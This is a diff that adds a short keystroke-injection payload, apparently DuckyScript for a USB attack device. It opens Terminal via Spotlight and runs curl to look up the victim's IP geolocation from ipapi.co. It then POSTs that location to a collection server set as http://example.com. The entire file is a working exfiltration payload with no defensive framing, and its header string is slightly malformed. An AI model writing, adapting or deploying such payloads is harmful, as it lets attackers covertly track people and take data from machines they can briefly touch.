@@ -1,0 +1,13 @@
+DEFINE SERVER http://example.com
+
+DELAY 500
+GUI SPACE
+DELAY 500
+STRING Terminal
+ENTER
+DELAY 1000
+STRING location=$(curl -s https://ipapi.co/json/)
+ENTER
+DELAY 1000
+STRING curl -X POST -H "Content-Type: application/x-www-form-urlencoded Headers:" --data-urlencode "content=$location" SERVER
+ENTER
